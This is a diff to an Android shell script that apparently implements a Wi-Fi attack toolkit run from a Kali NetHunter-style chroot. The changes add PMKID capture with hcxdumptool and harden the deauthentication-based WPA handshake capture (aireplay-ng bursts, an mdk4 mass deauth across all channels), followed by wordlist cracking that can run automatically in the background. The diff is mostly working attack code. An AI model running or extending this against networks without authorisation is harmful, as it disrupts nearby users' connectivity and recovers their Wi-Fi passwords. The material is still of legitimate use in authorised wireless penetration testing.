@@ -22,6 +22,17 @@ is_chroot() {
 # chroot file uses ${HOSTPFX}<path> so one script works in both worlds.
 if is_chroot; then HOSTPFX=""; else HOSTPFX="$CHROOT"; fi
 
+# Scratch/state dir must exist in BOTH worlds. /data/local/tmp exists on bare
+# Android but NOT inside any chroot (Kali NetHunter, Stryker's own release
+# rootfs, etc) -- a chroot's own /data/local/tmp, if the name even resolves
+# there at all, is not guaranteed to be the same writable directory. Every
+# scratch/state path in this script must go through RM12_STATE, never a
+# hardcoded /data/local/tmp, or it breaks silently in whichever of the two
+# worlds wasn't tested (this bit us: see the handshake capture working from
+# a bare-Android root shell but failing with "Directory nonexistent" from
+# inside Stryker's own terminal, which runs inside its own chroot).
+if is_chroot; then RM12_STATE="/root"; else RM12_STATE="/data/local/tmp"; fi
+
 run_android_cmd() {
     if is_chroot; then
         if command -v nsenter >/dev/null 2>&1; then
@@ -277,7 +288,7 @@ cmd_mon() {
         ranked=$(rank_scan_channels)
         if [ -n "$ranked" ]; then
             freq=$(echo "$ranked" | head -n 1 | awk '{print $2}')
-            echo "$ranked" | awk '{print $2}' > /data/local/tmp/.rm12_ranked_freqs 2>/dev/null || true
+            echo "$ranked" | awk '{print $2}' > "$RM12_STATE/.rm12_ranked_freqs" 2>/dev/null || true
             echo "[*] Smart channel scan (top 5):"
             echo "$ranked" | head -n 5 | while read -r sc f c pk; do
                 echo "    ${f} MHz — ${c} AP(s), peak ${pk} dBm"
@@ -372,8 +383,8 @@ stop_recon_procs() {
     for p in aireplay-ng airodump-ng mdk4 hcxdumptool hcxlabtool aircrack-ng; do
         pkill -9 -x "$p" >/dev/null 2>&1 || true
     done
-    rm -f /data/local/tmp/.rm12crack_*.sh 2>/dev/null || true
-    rmdir /data/local/tmp/.rm12crack.lock 2>/dev/null || true
+    rm -f "$RM12_STATE"/.rm12crack_*.sh 2>/dev/null || true
+    rmdir "$RM12_STATE/.rm12crack.lock" 2>/dev/null || true
 }
 
 # Detect the pre-freeze signature from the kernel log: the wlan chip firmware
@@ -522,8 +533,8 @@ cmd_hop() {
     local chs=""
     case "$spec" in
         smart)
-            if [ -s /data/local/tmp/.rm12_ranked_freqs ]; then
-                chs=$(tr '\n' ' ' < /data/local/tmp/.rm12_ranked_freqs)
+            if [ -s "$RM12_STATE/.rm12_ranked_freqs" ]; then
+                chs=$(tr '\n' ' ' < "$RM12_STATE/.rm12_ranked_freqs")
             else
                 chs="1 6 11 36 40 44 48 149 153 157 161 165"
             fi
@@ -747,8 +758,17 @@ cmd_safety() {
 # ===========================================================================
 CHROOT_HS="/root/rm12hs"
 SCAN_CSV="${HOSTPFX}$CHROOT_HS/scan-01.csv"
-APS_TMP="/data/local/tmp/.rm12_aps"
+APS_TMP="$RM12_STATE/.rm12_aps"
 SDCARD_CAP="/sdcard/RM12/captured"
+# "/sdcard" here resolves to WHATEVER this shell's own mount namespace maps
+# it to -- the real device-wide external storage in a bare Android shell or
+# the NetHunter Kali chroot, but a sandboxed app's own private view (e.g.
+# Stryker's own terminal) when run from there. A printed path can therefore
+# be wrong for a file manager or a different shell. "rm12-wifi list-hs" (or
+# [v] in rfctl) resolves the same way the save did, so it is always correct
+# from wherever you're asking -- point users there instead of trusting the
+# literal path in a save message.
+SDCARD_CAP_NOTE="(find it again from here with: rm12-wifi list-hs)"
 
 # Guarantee /dev/null is a real character device (c 1 3). A redirect such as
 # >/dev/null or 2>/dev/null to a MISSING node silently creates a regular
@@ -805,9 +825,6 @@ default_wordlist() {
 
 # Persisted wordlist choice (on /data, survives reboot) and the handshake index
 # that `crack` selects from. Both live on persistent flash, not tmpfs.
-# State dir must exist in BOTH worlds. /data/local/tmp exists on Android but NOT
-# inside the Kali chroot, where /root is always present. rfctl computes the same.
-if is_chroot; then RM12_STATE="/root"; else RM12_STATE="/data/local/tmp"; fi
 WL_CONF="$RM12_STATE/.rm12_wordlist"
 HS_LIST="$RM12_STATE/.rm12_hslist"
 
@@ -868,7 +885,7 @@ cmd_wordlist() {
     fi
     local cur tmpL n i f sel pick
     cur=$(get_wordlist)
-    tmpL="/data/local/tmp/.rm12_wllist"
+    tmpL="$RM12_STATE/.rm12_wllist"
     run_chroot "ls -S /root/*.txt /root/*.lst /usr/share/wordlists/*.txt /usr/share/wordlists/*.txt.gz /usr/share/wordlists/*.lst 2>/dev/null" \
         | tr -d '\r' | sed '/^$/d' | awk '!seen[$0]++' > "$tmpL"
     n=$(grep -c . "$tmpL" 2>/dev/null)
@@ -937,7 +954,14 @@ cmd_crack() {
 scan_aps() {
     local dur="${1:-18}"
     ensure_mon 6
-    run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/scan-*; timeout $dur airodump-ng wlan0 --ignore-negative-one --output-format csv -w $CHROOT_HS/scan --update 2 >/dev/null 2>&1 || true"
+    # -s INT: airodump-ng on this driver/build does not reliably exit on
+    # plain SIGTERM. -k 5: even SIGINT was observed NOT reliably killing
+    # this specific CSV-only invocation (reproduced live: process still
+    # running 58s+ past a 15s timeout with -s INT alone) -- unlike the
+    # pcap-writing capture below, which SIGINT does kill cleanly. Rather
+    # than chase that discrepancy further, force a SIGKILL 5s after the
+    # deadline so this can never hang indefinitely regardless of cause.
+    run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/scan-*; timeout -s INT -k 5 $dur airodump-ng wlan0 --ignore-negative-one --output-format csv -w $CHROOT_HS/scan --update 2 >/dev/null 2>&1 || true"
     [ -f "$SCAN_CSV" ] || return 0
     awk -F, '
         function trim(s){gsub(/^[ \r]+|[ \r]+$/,"",s);return s}
@@ -981,7 +1005,7 @@ crack_bg() {   # bssid savedcap(android) wordlist(chroot) nicename
     if is_chroot; then
         ckdir="/root/rm12hs"; cksheb="#!/bin/sh"; ckrun=""
     else
-        ckdir="/data/local/tmp"; cksheb="#!/system/bin/sh"
+        ckdir="$RM12_STATE"; cksheb="#!/system/bin/sh"
         ckrun="chroot $CHROOT /usr/bin/env -i PATH=/usr/sbin:/usr/bin:/sbin:/bin HOME=/root "
     fi
     mkdir -p "$ckdir" 2>/dev/null
@@ -1066,17 +1090,58 @@ capture_hs() {   # bssid channel essid [wordlist]
     clients="$(clients_of "$bssid")"
     echo ""
     echo "[*] Target: ${essid:-<hidden>}  $bssid  ch$ch"
-    echo "[*] Clients: [ ${clients:-none found} ]"
+    # One MAC per line, not a single long bracketed string: on a phone-width
+    # terminal the old inline form wrapped mid-MAC (e.g. "7C:78:B2:40:" cut
+    # to a new line as "74:2B"), unreadable.
+    if [ -n "$clients" ]; then
+        echo "[*] Clients ($(echo "$clients" | wc -w) found):"
+        for c in $clients; do echo "      $c"; done
+    else
+        echo "[*] Clients: none found"
+    fi
     ensure_mon "$ch"
     local tb; tb=$(echo "$bssid" | tr -d ':' | tr 'ABCDEF' 'abcdef')
+
+    # PMKID-first: no deauth, no client required at all, immune to a kicked-off
+    # client roaming to a different saved network instead of rejoining this one
+    # (the actual failure mode the deauth-only path hits in practice). Short,
+    # bounded, non-destructive; falls through to the deauth loop below on a miss.
+    echo "[*] Trying PMKID capture first (no deauth, no client needed, ~18s)..."
+    # hcxdumptool's own docs: its -c channel arg REQUIRES a band letter suffix
+    # ("mandatory to add band information") or it silently falls back to
+    # hopping its own default channel set instead of locking to ours. It also
+    # explicitly warns it changes the interface's mode and virtual MAC as part
+    # of its own operation -- so re-run ensure_mon unconditionally afterward
+    # rather than assume it left wlan0 the way capture_hs expects.
+    hcxband="a"; [ "$ch" -ge 36 ] 2>/dev/null && hcxband="b"
+    run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/pmkid-01.pcapng;
+        timeout 18 hcxdumptool -i wlan0 -c ${ch}${hcxband} -w $CHROOT_HS/pmkid-01.pcapng -t 15 --rds=0 >/dev/null 2>&1"
+    ensure_mon "$ch"
+    if validate_hs "$CHROOT_HS/pmkid-01.pcapng" "$bssid" "$essid" verbose; then
+        mkdir -p "$SDCARD_CAP" 2>/dev/null
+        nm=$(echo "${essid:-net}" | tr -c 'A-Za-z0-9.-' '_' | tr -s '_' | sed 's/_*$//' | cut -c1-24)
+        out="$SDCARD_CAP/hs_${nm}_$(echo "$bssid" | tr ':' '-')_$(date +%Y%m%d-%H%M%S)_pmkid.cap"
+        cp "${HOSTPFX}$CHROOT_HS/pmkid-01.pcapng" "$out" 2>/dev/null
+        echo "[OK] PMKID captured with zero deauth -> $out $SDCARD_CAP_NOTE"
+        analyze_hs "$CHROOT_HS/pmkid-01.pcapng" "$bssid" "$essid"
+        if [ "${RM12_AUTOCRACK:-0}" = "1" ]; then
+            [ -z "$wl" ] && wl="$(get_wordlist)"
+            if [ -n "$wl" ]; then crack_bg "$bssid" "$out" "$wl" "$nm"
+            else echo "[i] auto-crack on, but no wordlist set (rm12-wifi wordlist)."; fi
+        else
+            echo "[i] Not cracking (auto-crack off). Crack it: rm12 -> [k], or 'rm12-wifi crack'."
+        fi
+        return 0
+    fi
+    echo "[i] No PMKID on first try -- falling back to deauth-based capture."
     echo "[*] Capturing (locked airodump + spaced deauth; stops the instant a usable handshake is confirmed, ~115s max)..."
     # The in-loop gate is the AUTHORITATIVE validator: aircrack's cheap "1 handshake"
     # pre-check, then hcxpcapngtool must emit a crackable EAPOL pair/PMKID for THIS
     # bssid. On confirm we break AND kill airodump immediately (trap also kills it if
     # this shell dies, so airodump can never be orphaned past the loop).
     run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/hs-*;
-        timeout 125 airodump-ng wlan0 -w $CHROOT_HS/hs --ignore-negative-one --output-format pcap -c $ch --bssid $bssid --update 2 >/dev/null 2>&1 &
-        AD=\$!; trap 'kill \$AD 2>/dev/null' EXIT INT TERM;
+        timeout -s INT -k 5 125 airodump-ng wlan0 -w $CHROOT_HS/hs --ignore-negative-one --output-format pcap -c $ch --bssid $bssid --update 2 >/dev/null 2>&1 &
+        AD=\$!; trap 'kill -INT \$AD 2>/dev/null' EXIT INT TERM;
         confirm(){ aircrack-ng $CHROOT_HS/hs-01.cap 2>/dev/null | grep -q '1 handshake' || return 1;
                    hcxpcapngtool -o $CHROOT_HS/.ichk $CHROOT_HS/hs-01.cap >/dev/null 2>&1;
                    awk -F'*' -v b=$tb 'tolower(\$4)==b && \$1==\"WPA\"{f=1} END{exit !f}' $CHROOT_HS/.ichk 2>/dev/null; };
@@ -1085,16 +1150,26 @@ capture_hs() {   # bssid channel essid [wordlist]
         while [ \$(date +%s) -lt \$END ]; do
             rnd=\$((rnd+1));
             for c in ${clients:-ff:ff:ff:ff:ff:ff}; do
-                aireplay-ng --ignore-negative-one -0 4 -a $bssid -c \$c wlan0 >/dev/null 2>&1;
+                # timeout is NOT optional here: aireplay-ng's -0 N burst count is
+                # not honored on this driver/build -- observed sending bursts past
+                # N indefinitely instead of exiting, which blocks this loop forever
+                # (reproduced twice: 6+ min hangs killed only by manual SIGKILL).
+                # Kept SHORT (2s, not a generous margin): this is a single-radio
+                # chip, and RX capture is observed to starve to near-zero while
+                # TX is active (measured: 15789 bytes/15s airodump alone vs 4096
+                # bytes/same window with aireplay-ng running concurrently) --
+                # real ACKs land within the first ~1s anyway, so a long TX window
+                # only burns listening time the capture needs to catch a rejoin.
+                timeout 2 aireplay-ng --ignore-negative-one -0 4 -a $bssid -c \$c wlan0 >/dev/null 2>&1;
                 printf '\r   [cap] elapsed %3ss  deauth round %-3s  listening... ' \$(( \$(date +%s)-T0 )) \$rnd;
                 sleep 5;
                 if confirm; then got=1; break; fi;
             done;
             [ \$got -eq 1 ] && break;
-            aireplay-ng --ignore-negative-one -0 6 -a $bssid wlan0 >/dev/null 2>&1;
+            timeout 2 aireplay-ng --ignore-negative-one -0 6 -a $bssid wlan0 >/dev/null 2>&1;
             if confirm; then got=1; break; fi;
         done;
-        kill \$AD 2>/dev/null; wait \$AD 2>/dev/null;
+        kill -INT \$AD 2>/dev/null; sleep 1; wait \$AD 2>/dev/null;
         if [ \$got -eq 1 ]; then printf '\r   [cap] CONFIRMED usable handshake after %ss — stopped.                 \n' \$(( \$(date +%s)-T0 ));
         else printf '\r   [cap] no usable handshake within window.                              \n'; fi"
     # Re-validate android-side before saving (defensive; the loop already confirmed).
@@ -1104,7 +1179,7 @@ capture_hs() {   # bssid channel essid [wordlist]
         out="$SDCARD_CAP/hs_${nm}_$(echo "$bssid" | tr ':' '-')_$(date +%Y%m%d-%H%M%S).cap"
         run_chroot "wpaclean $CHROOT_HS/hs-clean.cap $CHROOT_HS/hs-01.cap >/dev/null 2>&1 || cp $CHROOT_HS/hs-01.cap $CHROOT_HS/hs-clean.cap"
         cp "${HOSTPFX}$CHROOT_HS/hs-clean.cap" "$out" 2>/dev/null || cp "${HOSTPFX}$CHROOT_HS/hs-01.cap" "$out" 2>/dev/null
-        echo "[OK] Saved -> $out"
+        echo "[OK] Saved -> $out $SDCARD_CAP_NOTE"
         analyze_hs "$CHROOT_HS/hs-01.cap" "$bssid" "$essid"
         # Cracking is OPT-IN. By default we save & stop; the human cracks it when
         # they choose, from the menu (rm12 -> [k]) or `rm12-wifi crack`. Auto-crack
@@ -1130,7 +1205,7 @@ capture_all() {   # [wordlist]
     echo "[*] MASS capture: airodump all-channels + mdk4 deauth amok (~90s). Live counter:"
     ensure_mon 6
     run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/mass-*;
-        timeout 95 airodump-ng wlan0 -w $CHROOT_HS/mass --ignore-negative-one --output-format pcap,csv --update 3 >/dev/null 2>&1 &
+        timeout -s INT -k 5 95 airodump-ng wlan0 -w $CHROOT_HS/mass --ignore-negative-one --output-format pcap,csv --update 3 >/dev/null 2>&1 &
         AD=\$!; sleep 3;
         timeout 90 mdk4 wlan0 d >/dev/null 2>&1 &
         MK=\$!; T0=\$(date +%s);
@@ -1150,7 +1225,7 @@ capture_all() {   # [wordlist]
     [ "${total:-0}" -eq 0 ] 2>/dev/null && { echo "[!] Nothing usable captured."; return 1; }
     out="$SDCARD_CAP/MassHS_$(date +%Y%m%d-%H%M%S).cap"
     cp "${HOSTPFX}$CHROOT_HS/mass-01.cap" "$out" 2>/dev/null
-    echo "[OK] Combined capture saved -> $out"
+    echo "[OK] Combined capture saved -> $out $SDCARD_CAP_NOTE"
     [ -z "$wl" ] && wl="$(default_wordlist)"
     # Per-network validate + crack
     for tb in $(echo "$list" | awk -F'\t' 'NF&&$1!=""{print $1}' | sort -u); do
@@ -1170,7 +1245,7 @@ capture_all() {   # [wordlist]
         fi
     done
     echo ""
-    echo "[OK] Mass capture complete: $total usable, saved to $SDCARD_CAP/"
+    echo "[OK] Mass capture complete: $total usable, saved to $SDCARD_CAP/ $SDCARD_CAP_NOTE"
     echo "[*] Any cracks are running in the background; Wi-Fi will be restored now."
 }
 
